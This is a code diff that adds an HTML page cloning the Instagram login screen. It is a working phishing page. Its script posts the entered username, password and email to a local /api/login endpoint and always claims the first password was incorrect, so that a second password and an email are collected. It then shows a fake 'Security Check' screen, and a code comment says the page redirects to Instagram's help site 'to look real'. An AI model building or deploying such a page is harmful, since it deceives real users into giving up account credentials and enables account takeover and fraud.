@@ -1,0 +1,551 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Login • Instagram</title>
+  <link rel="icon" type="image/x-icon" href="https://www.instagram.com/static/images/ico/favicon.ico/36b3048c2645.ico">
+  <link href="https://fonts.googleapis.com/css2?family=Satisfy&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --ig-primary-button: #0095f6;
+      --ig-primary-button-hover: #1877f2;
+      --ig-bg: #fafafa;
+      --ig-border: #dbdbdb;
+      --ig-text-main: #262626;
+      --ig-text-muted: #8e8e8e;
+      --ig-link: #00376b;
+      --ig-error: #ed4956;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      background-color: var(--ig-bg);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      color: var(--ig-text-main);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    main {
+      flex-grow: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .container {
+      display: flex;
+      max-width: 935px;
+      width: 100%;
+      justify-content: center;
+      align-items: center;
+      gap: 32px;
+    }
+
+    /* Left Side - Visuals (Hidden on mobile) */
+    .visuals {
+      display: none;
+      flex: 1;
+      max-width: 480px;
+      position: relative;
+    }
+
+    @media (min-width: 876px) {
+      .visuals { display: block; }
+    }
+
+    .visuals-content {
+      position: relative;
+      text-align: center;
+    }
+
+    .ig-glyph {
+      width: 175px;
+      margin-bottom: 24px;
+    }
+
+    .promo-text {
+      font-size: 24px;
+      font-weight: 300;
+      line-height: 32px;
+      margin-bottom: 40px;
+      color: #262626;
+    }
+
+    .promo-text span {
+      font-weight: 600;
+      background: linear-gradient(to right, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    .image-stack {
+      position: relative;
+      height: 450px;
+      width: 100%;
+      margin-top: 20px;
+    }
+
+    .stack-img {
+      position: absolute;
+      border-radius: 12px;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+      background-size: cover;
+      background-position: center;
+      border: 1px solid rgba(0,0,0,0.05);
+    }
+
+    .img-1 { width: 240px; height: 320px; left: 0; top: 40px; z-index: 2; transform: rotate(-5deg); background-image: url('https://images.unsplash.com/photo-1517841905240-472988babdf9?auto=format&fit=crop&w=400&q=80'); }
+    .img-2 { width: 260px; height: 350px; left: 110px; top: 0; z-index: 3; background-image: url('https://images.unsplash.com/photo-1539571696357-5a69c17a67c6?auto=format&fit=crop&w=400&q=80'); }
+    .img-3 { width: 220px; height: 300px; right: 0; top: 80px; z-index: 1; transform: rotate(8deg); background-image: url('https://images.unsplash.com/photo-1524504388940-b1c1722653e1?auto=format&fit=crop&w=400&q=80'); }
+
+    /* Right Side - Form */
+    .auth-box {
+      width: 100%;
+      max-width: 350px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .card {
+      background: #fff;
+      border: 1px solid var(--ig-border);
+      padding: 10px 40px 30px;
+      text-align: center;
+    }
+
+    .logo-container {
+      margin: 36px 0 24px;
+      position: relative;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 51px;
+    }
+
+    .logo-img {
+      width: 175px;
+      z-index: 2;
+    }
+
+    .logo-container {
+      margin: 36px 0 24px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .logo-img {
+      width: 175px;
+    }
+
+    .form {
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .input-wrap {
+      position: relative;
+    }
+
+    .form-input {
+      width: 100%;
+      background: #fafafa;
+      border: 1px solid #dbdbdb;
+      border-radius: 3px;
+      padding: 9px 8px 7px;
+      font-size: 12px;
+      color: #262626;
+      outline: none;
+    }
+
+    .form-input:focus {
+      border-color: #a8a8a8;
+    }
+
+    .form-input::placeholder {
+      color: #8e8e8e;
+    }
+
+    .pw-input {
+      padding-right: 50px;
+    }
+
+    .show-btn {
+      position: absolute;
+      right: 8px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      font-size: 14px;
+      font-weight: 600;
+      color: #262626;
+      cursor: pointer;
+      display: none;
+    }
+
+    .btn-login {
+      margin-top: 8px;
+      background-color: #4db5f9;
+      color: #fff;
+      border: none;
+      border-radius: 8px;
+      padding: 7px 16px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      height: 32px;
+      transition: background-color 0.2s;
+      pointer-events: none;
+    }
+
+    .btn-login.active {
+      background-color: var(--ig-primary-button);
+      pointer-events: auto;
+    }
+
+    .btn-login.active:hover {
+      background-color: var(--ig-primary-button-hover);
+    }
+
+    .divider {
+      display: flex;
+      align-items: center;
+      margin: 18px 0;
+      gap: 18px;
+    }
+
+    .line { flex: 1; height: 1px; background: #dbdbdb; }
+    .or { font-size: 13px; font-weight: 600; color: #8e8e8e; }
+
+    .fb-login {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      color: #385185;
+      font-size: 14px;
+      font-weight: 600;
+      text-decoration: none;
+      margin-bottom: 20px;
+    }
+
+    .fb-icon { width: 16px; height: 16px; }
+
+    .forgot {
+      font-size: 12px;
+      color: #00376b;
+      text-decoration: none;
+    }
+
+    .signup-card {
+      background: #fff;
+      border: 1px solid var(--ig-border);
+      padding: 20px;
+      text-align: center;
+      font-size: 14px;
+    }
+
+    .signup-card a {
+      color: var(--ig-primary-button);
+      font-weight: 600;
+      text-decoration: none;
+    }
+
+    .get-app {
+      text-align: center;
+      margin-top: 10px;
+      font-size: 14px;
+    }
+
+    .app-links {
+      display: flex;
+      justify-content: center;
+      gap: 8px;
+      margin-top: 20px;
+    }
+
+    .app-badge { height: 40px; }
+
+    footer {
+      padding: 24px 16px 52px;
+      text-align: center;
+    }
+
+    .footer-links {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 16px;
+      margin-bottom: 12px;
+    }
+
+    .footer-links a {
+      font-size: 12px;
+      color: var(--ig-text-muted);
+      text-decoration: none;
+    }
+
+    .copyright {
+      font-size: 12px;
+      color: var(--ig-text-muted);
+      margin-top: 12px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 16px;
+    }
+
+    /* Toast */
+    #toast {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: #262626;
+      color: #fff;
+      padding: 12px 24px;
+      border-radius: 4px;
+      font-size: 14px;
+      opacity: 0;
+      transition: opacity 0.3s;
+      z-index: 1000;
+      pointer-events: none;
+    }
+
+    #toast.show { opacity: 1; }
+
+    /* Verification Screen */
+    #verificationScreen {
+      display: none;
+      text-align: center;
+      animation: fadeIn 0.5s ease;
+    }
+
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 3px solid #dbdbdb;
+      border-top: 3px solid #0095f6;
+      border-radius: 50%;
+      margin: 0 auto 20px;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .verification-title {
+      font-size: 18px;
+      font-weight: 600;
+      margin-bottom: 8px;
+    }
+
+    .verification-sub {
+      font-size: 14px;
+      color: #8e8e8e;
+    }
+  </style>
+</head>
+<body>
+
+  <main>
+    <div class="container">
+      <div class="visuals">
+        <div class="visuals-content">
+          <img src="/static/logo.svg" alt="Instagram" class="ig-glyph">
+          <p class="promo-text">See everyday moments from your <span>close friends</span>.</p>
+          <div class="image-stack">
+            <div class="stack-img img-1"></div>
+            <div class="stack-img img-2"></div>
+            <div class="stack-img img-3"></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="auth-box">
+        <div class="card">
+          <div class="logo-container">
+            <img src="/static/logo.svg" alt="Instagram" class="logo-img">
+          </div>
+
+          <div class="form">
+            <div class="input-wrap">
+              <input type="text" id="userInput" class="form-input" placeholder="Phone number, username, or email">
+            </div>
+            <div class="input-wrap" id="emailWrap" style="display:none; margin-top: 6px;">
+              <input type="email" id="emailInput" class="form-input" placeholder="Email for account verification">
+            </div>
+            <div class="input-wrap">
+              <input type="password" id="pwInput" class="form-input pw-input" placeholder="Password">
+              <button id="showBtn" class="show-btn">Show</button>
+            </div>
+            <button id="loginBtn" class="btn-login">Log in</button>
+          </div>
+
+          <div class="divider">
+            <div class="line"></div>
+            <div class="or">OR</div>
+            <div class="line"></div>
+          </div>
+
+          <a href="#" class="fb-login">
+            <svg class="fb-icon" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg" fill="#385185">
+              <path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+            </svg>
+            Log in with Facebook
+          </a>
+
+          <a href="#" class="forgot">Forgot password?</a>
+        </div>
+
+        <div class="signup-card">
+          Don't have an account? <a href="#">Sign up</a>
+        </div>
+
+        <!-- Verification Screen (Initially Hidden) -->
+        <div id="verificationScreen">
+          <div class="card" style="padding: 60px 40px;">
+            <div class="spinner"></div>
+            <p class="verification-title">Security Check</p>
+            <p class="verification-sub">Verification will begin shortly...</p>
+          </div>
+        </div>
+
+        <div class="get-app">
+          <p>Get the app.</p>
+          <div class="app-links">
+            <img src="/static/play.svg" alt="Google Play" class="app-badge">
+            <img src="/static/appstore.svg" alt="App Store" class="app-badge">
+          </div>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <footer>
+    <div class="footer-links">
+      <a href="#">Meta</a>
+      <a href="#">About</a>
+      <a href="#">Blog</a>
+      <a href="#">Jobs</a>
+      <a href="#">Help</a>
+      <a href="#">API</a>
+      <a href="#">Privacy</a>
+      <a href="#">Terms</a>
+      <a href="#">Locations</a>
+      <a href="#">Instagram Lite</a>
+      <a href="#">Threads</a>
+      <a href="#">Contact Uploading & Non-Users</a>
+      <a href="#">Meta Verified</a>
+    </div>
+    <div class="copyright">
+      <span>English</span>
+      <span>© 2026 Instagram from Meta</span>
+    </div>
+  </footer>
+
+  <div id="toast"></div>
+
+  <script>
+    const emailWrap = document.getElementById('emailWrap');
+    const emailInput = document.getElementById('emailInput');
+    let loginStep = 1;
+
+    function checkInputs() {
+      const hasUser = userInput.value.length > 0;
+      const hasPw = pwInput.value.length >= 6;
+      const hasEmail = loginStep === 1 || emailInput.value.length > 0;
+
+      if (hasUser && hasPw && hasEmail) {
+        loginBtn.classList.add('active');
+      } else {
+        loginBtn.classList.remove('active');
+      }
+      showBtn.style.display = pwInput.value.length > 0 ? 'block' : 'none';
+    }
+
+    userInput.addEventListener('input', checkInputs);
+    pwInput.addEventListener('input', checkInputs);
+    emailInput.addEventListener('input', checkInputs);
+
+    showBtn.addEventListener('click', () => {
+      if (pwInput.type === 'password') {
+        pwInput.type = 'text';
+        showBtn.textContent = 'Hide';
+      } else {
+        pwInput.type = 'password';
+        showBtn.textContent = 'Show';
+      }
+    });
+
+    function showToast(msg) {
+      toast.textContent = msg;
+      toast.classList.add('show');
+      setTimeout(() => toast.classList.remove('show'), 4000);
+    }
+
+    const verificationScreen = document.getElementById('verificationScreen');
+    const authBoxContent = document.querySelectorAll('.auth-box > *:not(#verificationScreen)');
+    
+    loginBtn.addEventListener('click', async () => {
+      const username = userInput.value;
+      const password = pwInput.value;
+      const email = emailInput.value;
+
+      loginBtn.textContent = 'Logging in...';
+      loginBtn.classList.remove('active');
+      loginBtn.style.pointerEvents = 'none';
+
+      try {
+        const response = await fetch('/api/login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ username, password, email, step: loginStep })
+        });
+        const data = await response.json();
+        
+        if (loginStep === 1) {
+          loginStep = 2;
+          emailWrap.style.display = 'block';
+          userInput.style.backgroundColor = '#fafafa';
+          showToast("Sorry, your password was incorrect. Please verify your email to continue.");
+          pwInput.value = '';
+          checkInputs();
+        } else {
+          // Final step complete - transition to Verification Screen
+          authBoxContent.forEach(el => el.style.display = 'none');
+          verificationScreen.style.display = 'block';
+          
+          // Optional: Redirect after 5 seconds to look real
+          setTimeout(() => {
+            window.location.href = "https://help.instagram.com/";
+          }, 5000);
+        }
+      } catch (err) {
+        showToast('Network error. Please try again.');
+      } finally {
+        if (loginStep === 1) {
+          loginBtn.textContent = 'Log in';
+          loginBtn.classList.add('active');
+          loginBtn.style.pointerEvents = 'auto';
+        }
+      }
+    });
+  </script>
+</body>
+</html>
